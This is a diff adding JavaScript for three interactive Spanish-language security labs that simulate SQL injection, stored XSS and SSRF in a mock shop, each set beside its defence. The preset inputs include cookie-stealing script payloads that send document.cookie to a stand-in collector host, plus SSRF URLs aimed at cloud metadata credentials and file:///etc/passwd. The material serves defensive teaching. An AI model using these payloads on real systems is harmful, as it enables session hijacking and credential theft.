+    if(r.error){const li=document.createElement('li');li.className='err';const s=document.createElement('small');s.textContent='el analizador se detiene';li.appendChild(s);li.appendChild(document.createTextNode('…'));tk.appendChild(li);}
+  }
+  if(r.error){
+    const p=document.createElement('p');p.className='c7l1-err';p.textContent='HTTP 500 · '+r.error;res.appendChild(p);
+    out.innerHTML='';
+    const o=document.createElement('span');o.textContent='La base rechazó la consulta y la tienda vulnerable muestra el mensaje de SQLite entero: el atacante sabe ahora que su entrada llega a la consulta y qué motor es. Eso ya es información, aunque no haya devuelto ninguna fila.';out.appendChild(o);return;
+  }
+  const t=document.createElement('table');t.className='c7l1-tbl';
+  const h=document.createElement('tr');['sku','nombre','precio'].forEach(x=>{const th=document.createElement('th');th.textContent=x;h.appendChild(th);});t.appendChild(h);
+  const pset=new Set(PROD.map(p=>p[0]));
+  r.filas.forEach(f=>{const tr=document.createElement('tr');if(!pset.has(f[0]))tr.className='s';f.forEach(c=>{const td=document.createElement('td');td.textContent=celda(c);tr.appendChild(td);});t.appendChild(tr);});
+  if(!r.filas.length){const p=document.createElement('p');p.className='c7l1-err';p.style.color='var(--muted)';p.textContent='(0 filas)';res.appendChild(p);}else res.appendChild(t);
+  const ajenas=r.filas.filter(f=>!pset.has(f[0])).length;
+  let msg;
+  if(modo==='par')msg='Con la consulta parametrizada la base recibe primero la consulta, con un hueco, y después el valor. Lo que escribiste, comillas y UNION incluidos, es solo el texto que se busca dentro de un nombre de producto: '+r.filas.length+' fila(s), ninguna ajena. El mismo ataque que en el modo vulnerable no hace nada.';
+  else if(ajenas>0)msg='Salieron '+ajenas+' filas que no son de la tabla de productos (en naranja): la entrada dejó de ser un dato y pasó a ser parte de la consulta. Con el caso de los hashes son los 12 MD5 de la tabla usuarios, el primer paso de la cadena de ataque de la tienda.';
+  else if(/ AND \(SELECT/i.test(q))msg='Una pregunta de sí o no: la tabla de resultados cambió ('+r.filas.length+' filas) según fuera cierta o falsa la condición. Repitiendo la pregunta carácter por carácter el atacante reconstruye el hash sin que la página muestre nunca un dato de usuarios (inyección ciega).';
+  else if(/' OR /i.test(q))msg='La condición siempre verdadera hace que devuelva '+r.filas.length+' filas: todas. Con el comentario <-- --> se descarta el resto de la consulta; sin él, la comilla final que pone la tienda rompe la condición y no cambia nada.'.replace('<-- -->','--');
+  else msg='Búsqueda normal: '+r.filas.length+' fila(s). Prueba un ataque del menú y compara con el modo de consulta parametrizada.';
+  out.innerHTML='';const o=document.createElement('span');o.textContent=msg;out.appendChild(o);
+}
+const sel=$('#c7l1-pre');
+PRE.forEach((p,i)=>{const o=document.createElement('option');o.value=i;o.textContent=p[0];sel.appendChild(o);});
+sel.addEventListener('change',()=>{$('#c7l1-q').value=PRE[+sel.value][1];pinta();});
+$('#c7l1-q').addEventListener('input',()=>{pinta();});
+function modoSet(m){modo=m;$('#c7l1-vul').setAttribute('aria-pressed',m==='vul');$('#c7l1-par').setAttribute('aria-pressed',m==='par');$('#c7l1-vul').classList.toggle('primary',m==='vul');$('#c7l1-par').classList.toggle('primary',m==='par');pinta();}
+$('#c7l1-vul').addEventListener('click',()=>modoSet('vul'));
+$('#c7l1-par').addEventListener('click',()=>modoSet('par'));
+$('#c7l1-rs').addEventListener('click',()=>{sel.value=0;$('#c7l1-q').value=PRE[0][1];modoSet('vul');});
+pinta();
+})();
+</script>
+<script>
+(function(){
+const raiz=document.querySelector('[id="07-lab-3"]');
+const $=s=>raiz.querySelector(s);
+const PRE=[
+ ['Reseña normal','Suena muy bien, llegó en tres días.'],
+ ['Una etiqueta inofensiva: negrita','<b>Excelente</b> producto'],
+ ['Un script que lee la cookie',"<script>new Image().src='https://recolector.example/?c='+document.cookie<\/script>"],
+ ['Sin etiqueta script: un manejador de evento','<img src=x onerror="new Image().src=\'https://recolector.example/?c=\'+document.cookie">'],
+ ['Un script que actúa sin leer la cookie',"<script>fetch('/cuenta/direccion?nueva=Calle+del+Atacante+1')<\/script>"]
+];
+const VACIOS=/^(img|br|hr|input|meta|link)$/i;
+function esc(s){return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;').replace(/'/g,'&#x27;');}
+function analizar(s){
+  /* Lector mínimo de HTML: arma un árbol de datos (no toca el DOM real de la página). */
+  const raizN={n:'li',hijos:[],attrs:[]};const pila=[raizN];
+  const re=/<(\/?)([a-zA-Z][a-zA-Z0-9]*)((?:[^>"']|"[^"]*"|'[^']*')*)>/g;let i=0,m;
+  while((m=re.exec(s))){
+    if(m.index>i)pila[pila.length-1].hijos.push({t:s.slice(i,m.index)});
+    i=m.index+m[0].length;
+    if(m[1]){ /* cierre */
+      for(let k=pila.length-1;k>0;k--){if(pila[k].n.toLowerCase()===m[2].toLowerCase()){pila.length=k;break;}}
+      continue;}
+    const attrs=[];const ar=/([a-zA-Z-]+)\s*(?:=\s*("[^"]*"|'[^']*'|[^\s"'>]+))?/g;let a;
+    while((a=ar.exec(m[3]))){attrs.push([a[1],a[2]?a[2].replace(/^["']|["']$/g,''):'']);}
+    const nodo={n:m[2].toLowerCase(),hijos:[],attrs:attrs};
+    pila[pila.length-1].hijos.push(nodo);
+    if(nodo.n==='script'){const fin=s.toLowerCase().indexOf('</script',i);const cont=fin<0?s.slice(i):s.slice(i,fin);
+      if(cont)nodo.hijos.push({t:cont,codigo:true});
+      if(fin<0){i=s.length;break;}
+      const cierre=s.indexOf('>',fin);i=cierre<0?s.length:cierre+1;re.lastIndex=i;continue;}
+    if(!VACIOS.test(nodo.n))pila.push(nodo);
+  }
+  if(i<s.length)pila[pila.length-1].hijos.push({t:s.slice(i)});
+  return raizN;
+}
+function activo(n){
+  let r=[];
+  if(n.t!==undefined)return r;
+  if(n.n==='script')r.push('elemento script');
+  (n.attrs||[]).forEach(a=>{if(/^on/i.test(a[0]))r.push('atributo '+a[0]);});
+  n.hijos.forEach(h=>{r=r.concat(activo(h));});
+  return r;
+}
+function dibuja(n,ul,bloq){
+  n.hijos.forEach(h=>{
+    const li=document.createElement('li');
+    if(h.t!==undefined){const s=document.createElement('span');s.className='tx';s.textContent='texto: "'+h.t+'"';li.appendChild(s);ul.appendChild(li);return;}
+    const s=document.createElement('span');s.className='el';s.textContent='<'+h.n+'>';li.appendChild(s);
+    h.attrs.forEach(a=>{const x=document.createElement('span');const ev=/^on/i.test(a[0]);x.className=ev?(bloq?'blq':'act'):'tx';x.textContent=' '+a[0]+(a[1]?'="'+a[1]+'"':'');li.appendChild(x);});
+    if(h.n==='script'){const x=document.createElement('span');x.className=bloq?'blq':'act';x.textContent=bloq?' (bloqueado por la CSP)':' ← código que se ejecuta';li.appendChild(x);}
+    if(h.hijos.length){const sub=document.createElement('ul');dibuja(h,sub,bloq);li.appendChild(sub);}
+    ul.appendChild(li);
+  });
+}
+let d1=false,d2=false,d3=false;
+function pinta(){
+  const txt=$('#c7l3-txt').value;
+  const salida=d1?esc(txt):txt;
+  $('#c7l3-html').textContent='<li><b>renata.ortiz</b>: '+salida+'</li>';
+  const arbol=analizar(salida);
+  const dom=$('#c7l3-dom');dom.textContent='';
+  const li=document.createElement('li');const e=document.createElement('span');e.className='el';e.textContent='<li>';li.appendChild(e);
+  const ul=document.createElement('ul');
+  const b=document.createElement('li');const sb=document.createElement('span');sb.className='el';sb.textContent='<b>';b.appendChild(sb);b.appendChild(document.createTextNode(' texto: "renata.ortiz"'));ul.appendChild(b);
+  const t0=document.createElement('li');const st=document.createElement('span');st.className='tx';st.textContent='texto: ": "';t0.appendChild(st);ul.appendChild(t0);
+  dibuja(arbol,ul,d3);li.appendChild(ul);dom.appendChild(li);
+  const act=activo(arbol);
+  const corre=act.length>0&&!d3;
+  const ck=$('#c7l3-ck');ck.textContent='';
+  const lin=(cls,t,t2)=>{const p=document.createElement('p');p.className='c7l3-ck';if(t2!==undefined){const bb=document.createElement('span');bb.className=cls;bb.textContent=t;p.appendChild(bb);p.appendChild(document.createTextNode(t2));}else p.textContent=t;ck.appendChild(p);};
+  lin('', 'Contenido activo en la reseña: '+(act.length?act.join(', '):'ninguno'));
+  lin(corre?'w':'g','¿Se ejecuta? ',corre?'sí: el navegador corre el código con el origen de la tienda':(act.length?'no: la CSP script-src \'none\' lo impide':'no hay nada que ejecutar'));
+  const leible=!d2;
+  lin('', 'document.cookie vale: ', leible?'sesion=MTA0Mg==':'"" (vacío: sesion es HttpOnly)');
+  const usaCookie=/document\.cookie/.test(txt);
+  if(corre&&usaCookie)lin(leible?'w':'g','Petición que sale hacia el atacante: ',leible?'GET https://recolector.example/?c=sesion%3DMTA0Mg%3D%3D':'GET https://recolector.example/?c= (sin la cookie)');
+  else if(corre)lin('w','El código actúa como Renata desde su página: ','puede hacer peticiones con su sesión (cambiar la dirección, publicar reseñas, leer pedidos) aunque no lea la cookie.');
+  else lin('','Petición que sale hacia el atacante: ','ninguna');
+  const out=$('#c7l3-out');out.innerHTML='';const o=document.createElement('span');
+  if(act.length===0)o.textContent=d1&&/[<>]/.test(txt)?'La salida codificada convirtió cada < en &lt;: el navegador dibuja la etiqueta como texto visible y no construye ningún elemento. Esa es la corrección de raíz.':'No hay contenido activo. '+(/<b>/.test(txt)?'Aun así la etiqueta <b> se convirtió en un elemento de verdad: la tienda deja que el usuario escriba HTML, y la puerta a un script está abierta.':'Prueba una de las reseñas de ataque.');
+  else if(corre&&leible&&usaCookie)o.textContent='El código se ejecutó y leyó la cookie de sesión: el atacante la recibe y puede entrar como Renata. Prueba cada defensa: HttpOnly le quita la cookie, la CSP le quita el código, la codificación le quita las etiquetas.';
+  else if(corre)o.textContent='El código se ejecutó. '+(usaCookie?'HttpOnly impidió leer la cookie, pero el script sigue corriendo dentro de la sesión de Renata: es una defensa parcial. ':'No le hizo falta la cookie: actuó con ella desde dentro. ')+'La CSP o la codificación sí impiden que corra.';
+  else o.textContent='La política de seguridad de contenido (script-src \'none\') hace que el navegador no ejecute ningún script de la página, aunque la tienda haya dejado pasar la etiqueta. Es la red de seguridad cuando falla la codificación.';
+  out.appendChild(o);
+}
+const sel=$('#c7l3-pre');
+PRE.forEach((p,i)=>{const o=document.createElement('option');o.value=i;o.textContent=p[0];sel.appendChild(o);});
+sel.addEventListener('change',()=>{$('#c7l3-txt').value=PRE[+sel.value][1];pinta();});
+$('#c7l3-txt').addEventListener('input',pinta);
+function tog(i){const f=[()=>d1=!d1,()=>d2=!d2,()=>d3=!d3][i-1];f();const v=[d1,d2,d3][i-1];$('#c7l3-d'+i).setAttribute('aria-pressed',v);$('#c7l3-d'+i).classList.toggle('primary',v);pinta();}
+[1,2,3].forEach(i=>$('#c7l3-d'+i).addEventListener('click',()=>tog(i)));
+$('#c7l3-rs').addEventListener('click',()=>{d1=d2=d3=false;[1,2,3].forEach(i=>{$('#c7l3-d'+i).setAttribute('aria-pressed','false');$('#c7l3-d'+i).classList.remove('primary');});sel.value=2;$('#c7l3-txt').value=PRE[2][1];pinta();});
+sel.value=2;$('#c7l3-txt').value=PRE[2][1];
+pinta();
+})();
+</script>
+<script>
+(function(){
+const raiz=document.querySelector('[id="07-lab-2"]');
+const $=s=>raiz.querySelector(s);
+const NS='http://www.w3.org/2000/svg';
+const META={
+ '/latest/meta-data/':'iam/\nhostname\n',
+ '/latest/meta-data/hostname':'tienda-web-1.interno\n',
+ '/latest/meta-data/iam/security-credentials/':'tienda-rol\n',
+ '/latest/meta-data/iam/security-credentials/tienda-rol':'{\n  "AccessKeyId": "AKIAEJEMPLO0000FALSO",\n  "SecretAccessKey": "secreto-de-ejemplo-no-usar-en-produccion",\n  "Token": "token-de-ejemplo",\n  "Expiration": "2026-12-31T23:59:59Z"\n}\n'};
+const PRE=[
+ ['Una imagen legítima','https://imagenes.tienda.ejemplo.com/lampara.jpg'],
+ ['Las credenciales del rol (F4)','http://127.0.0.1:8081/latest/meta-data/iam/security-credentials/tienda-rol'],
+ ['Listar el servicio de metadatos','http://127.0.0.1:8081/latest/meta-data/'],
+ ['Con el nombre localhost','http://localhost:8081/latest/meta-data/hostname'],
+ ['La IP como un solo número (la aceptan otros clientes)','http://2130706433:8081/latest/meta-data/hostname'],
+ ['La IP abreviada 127.1 (la aceptan otros clientes)','http://127.1:8081/latest/meta-data/iam/security-credentials/'],
+ ['Truco de la arroba (otros clientes)','http://imagenes.tienda.ejemplo.com@127.0.0.1:8081/latest/meta-data/'],
+ ['Dominio que empieza igual que el permitido','https://imagenes.tienda.ejemplo.com.atacante.example/x.jpg'],
+ ['Otro protocolo: file://','file:///etc/passwd']
+];
+let modo=0;
+function clasifica(u){
+  /* Lo que haría un cliente HTTP: normaliza el nombre y decide adónde va. */
+  let p;try{p=new URL(u);}catch(e){return {valida:false};}
+  const host=p.hostname.replace(/^\[|\]$/g,'');
+  const interno=/^(127\.\d+\.\d+\.\d+|localhost|::1|10\.\d+\.\d+\.\d+|192\.168\.\d+\.\d+|172\.(1[6-9]|2\d|3[01])\.\d+\.\d+|169\.254\.\d+\.\d+)$/i.test(host);
+  return {valida:true,esquema:p.protocol.replace(':',''),host:host,puerto:p.port||(p.protocol==='https:'?'443':'80'),ruta:p.pathname,usuario:p.username,interno:interno,
+    meta:interno&&p.port==='8081',imagenes:host==='imagenes.tienda.ejemplo.com'};
+}
+function decide(u){
+  const c=clasifica(u);
+  if(!c.valida)return {c:c,paso:false,motivo:'URL no válida'};
+  if(modo===2){
+    if(c.esquema==='https'&&c.host==='imagenes.tienda.ejemplo.com')return {c:c,paso:true};
+    return {c:c,paso:false,motivo:'HTTP 400: solo se aceptan imágenes de https://imagenes.tienda.ejemplo.com.'};}
+  if(modo===1&&/(127\.0\.0\.1|localhost)/i.test(u))return {c:c,paso:false,motivo:'HTTP 400: no se permiten direcciones internas (la regla busca 127.0.0.1 y localhost en el texto).'};
+  if(c.esquema!=='http'&&c.esquema!=='https')return {c:c,paso:false,motivo:'HTTP 400: URL no válida (solo http y https).'};
+  return {c:c,paso:true};
+}
+function el(n,a,t){const e=document.createElementNS(NS,n);for(const k in a)e.setAttribute(k,a[k]);if(t!==undefined)e.textContent=t;return e;}
+function dibuja(d){
+  const s=$('#c7l2-svg');s.textContent='';
+  const c=d.c||{};
+  const dest=!d.paso?null:(c.meta?'meta':(c.interno?'otro-int':(c.imagenes?'img':'web')));
+  s.appendChild(el('rect',{x:300,y:14,width:445,height:252,rx:10,class:'c7l2-nodo int',opacity:.35}));
+  s.appendChild(el('text',{x:312,y:32,class:'c7l2-tm'},'red interna de la tienda'));
+  s.appendChild(el('rect',{x:16,y:100,width:130,height:70,rx:8,class:'c7l2-nodo'}));
+  s.appendChild(el('text',{x:81,y:130,class:'c7l2-tx','text-anchor':'middle'},'Atacante'));
+  s.appendChild(el('text',{x:81,y:148,class:'c7l2-tm','text-anchor':'middle'},'con cuenta'));
+  s.appendChild(el('rect',{x:190,y:100,width:140,height:70,rx:8,class:'c7l2-nodo'}));
+  s.appendChild(el('text',{x:260,y:130,class:'c7l2-tx','text-anchor':'middle'},'Tienda'));
+  s.appendChild(el('text',{x:260,y:148,class:'c7l2-tm','text-anchor':'middle'},'POST /importar-imagen'));
+  const nodos=[['meta',470,40,'Servicio de metadatos','127.0.0.1:8081','int'],['img',470,120,'Imágenes públicas','imagenes.tienda.ejemplo.com','ok'],['web',470,200,'Otro sitio de Internet','p. ej. del atacante','']];
+  nodos.forEach(n=>{
+    const cl='c7l2-nodo '+n[5]+(dest===n[0]?' hit':'');
+    s.appendChild(el('rect',{x:n[1],y:n[2],width:240,height:56,rx:8,class:cl}));
+    s.appendChild(el('text',{x:n[1]+120,y:n[2]+25,class:'c7l2-tx','text-anchor':'middle'},n[3]));
+    s.appendChild(el('text',{x:n[1]+120,y:n[2]+42,class:'c7l2-tm','text-anchor':'middle'},n[4]));
+    const y=n[2]+28;const activa=dest===n[0]||(dest==='otro-int'&&n[0]==='meta');
+    if(activa)s.appendChild(el('line',{x1:332,y1:135,x2:468,y2:y,class:'c7l2-fl '+(n[0]==='meta'?'w':'g')}));
+  });
+  s.appendChild(el('line',{x1:148,y1:135,x2:188,y2:135,class:'c7l2-fl w'}));
+  s.appendChild(el('line',{x1:168,y1:60,x2:168,y2:230,class:'c7l2-fr'}));
+  s.appendChild(el('text',{x:172,y:56,class:'c7l2-tm'},'frontera'));
+  if(!d.paso){s.appendChild(el('text',{x:400,y:142,class:'c7l2-tx','text-anchor':'middle',fill:'var(--warm)'},'✕ bloqueada'));}
+}
+function pinta(){
+  const u=$('#c7l2-url').value;
+  const d=decide(u);
+  dibuja(d);
+  const c=d.c||{};
+  const pr=$('#c7l2-parse'),rs=$('#c7l2-resp'),out=$('#c7l2-out');
+  pr.textContent=c.valida===false?'(no es una URL)':'esquema: '+c.esquema+'\nusuario: '+(c.usuario||'(ninguno)')+'\nnombre: '+c.host+'\npuerto: '+c.puerto+'\nruta: '+c.ruta+'\n¿red interna? '+(c.interno?'sí':'no');
+  let txt;
+  if(!d.paso)txt=d.motivo;
+  else if(c.meta)txt=META[c.ruta]!==undefined?META[c.ruta]:'404\n';
+  else if(c.interno)txt='No se pudo descargar: no hay nada escuchando ahí.';
+  else if(c.imagenes)txt='(los bytes de la imagen)';
+  else txt='No se pudo descargar (en un servidor real, la petición habría salido a Internet y el dueño de ese sitio vería la IP de la tienda).';
+  rs.textContent=txt;
+  out.innerHTML='';const o=document.createElement('span');
+  let m;
+  if(!d.paso)m=(modo===2?'La lista de lo permitido comprueba el esquema y el nombre ya interpretado, no el texto: ningún truco de escritura llega al servicio interno. ':'')+'La tienda no llegó a hacer la petición.';
+  else if(c.meta&&/credentials\/tienda-rol$/.test(c.ruta))m='El servidor, que sí puede ver el servicio interno, lo visitó por el atacante y le entregó las credenciales del rol (falsas aquí). En una nube real, con esas credenciales se actúa con los permisos del servidor.';
+  else if(c.meta)m='El atacante recorre el servicio de metadatos como un directorio y encuentra dónde están las credenciales.';
+  else if(modo===1&&c.interno)m='La lista negra miraba el texto «'+u.split('/')[2]+'», y el cliente HTTP lo interpretó como '+c.host+': es la misma máquina escrita de otra forma (lo hacen clientes como curl o un navegador; la biblioteca urllib de Python, que usa tienda_lab.py, las rechazó en una prueba en Windows: allí solo funcionaron 127.0.0.1 y localhost). Por eso se verifica el destino ya resuelto, o mejor, se permite solo lo conocido.';
+  else if(c.imagenes)m='Caso legítimo: la tienda baja una imagen de su servidor de imágenes.';
+  else m='La petición sale a un destino que el atacante eligió. Aunque no toque la red interna, la tienda hace de intermediario del atacante.';
+  o.textContent=m;out.appendChild(o);
+}
+const sel=$('#c7l2-pre');
+PRE.forEach((p,i)=>{const o=document.createElement('option');o.value=i;o.textContent=p[0];sel.appendChild(o);});
+sel.addEventListener('change',()=>{$('#c7l2-url').value=PRE[+sel.value][1];pinta();});
+$('#c7l2-url').addEventListener('input',pinta);
+function setModo(m){modo=m;[0,1,2].forEach(i=>{const b=$('#c7l2-m'+i);b.setAttribute('aria-pressed',i===m);b.classList.toggle('primary',i===m);});pinta();}
+[0,1,2].forEach(i=>$('#c7l2-m'+i).addEventListener('click',()=>setModo(i)));
+$('#c7l2-url').value=PRE[0][1];
+pinta();
+})();
+</script>
+</body>
+</html>
